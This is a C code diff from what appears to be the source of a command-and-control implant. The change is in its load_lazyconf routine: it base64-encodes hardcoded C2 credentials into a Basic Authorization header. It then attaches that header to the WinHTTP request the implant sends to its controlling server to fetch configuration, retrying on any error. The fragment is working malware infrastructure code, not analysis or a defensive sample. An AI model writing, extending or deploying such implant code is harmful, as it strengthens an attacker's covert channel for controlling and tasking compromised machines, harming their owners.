@@ -1739,7 +1739,41 @@ BOOL load_lazyconf() {
             }
         }
 
-        // No hay headers ni datos
+        // Basic auth over the embedded C2 credentials
+        char auth_header[512];
+        char auth_plain[256];
+        int auth_len = snprintf(auth_plain, sizeof(auth_plain), "%s:%s", C2_USER, C2_PASS);
+        if (auth_len < 0 || auth_len >= (int)sizeof(auth_plain)) {
+            WinHttpCloseHandle(hRequest);
+            WinHttpCloseHandle(hConnect);
+            WinHttpCloseHandle(hSession);
+            Sleep(1000);
+            continue;
+        }
+        char* auth_b64 = base64_encode((const unsigned char*)auth_plain, (size_t)auth_len);
+        if (!auth_b64) {
+            WinHttpCloseHandle(hRequest);
+            WinHttpCloseHandle(hConnect);
+            WinHttpCloseHandle(hSession);
+            Sleep(1000);
+            continue;
+        }
+        int hdr_len = snprintf(auth_header, sizeof(auth_header),
+            "Authorization: Basic %s\r\n", auth_b64);
+        if (hdr_len < 0 || hdr_len >= (int)sizeof(auth_header)) {
+            free(auth_b64);
+            WinHttpCloseHandle(hRequest);
+            WinHttpCloseHandle(hConnect);
+            WinHttpCloseHandle(hSession);
+            Sleep(1000);
+            continue;
+        }
+        free(auth_b64);
+        if (!WinHttpAddRequestHeaders(hRequest, UTF8ToWide(auth_header), (DWORD)-1,
+            WINHTTP_ADDREQ_FLAG_ADD)) {
+            printf("[-] load_lazyconf: headers error\n");
+            fflush(stdout);
+        }
         BOOL sent = WinHttpSendRequest(
             hRequest,
             WINHTTP_NO_ADDITIONAL_HEADERS, 0,
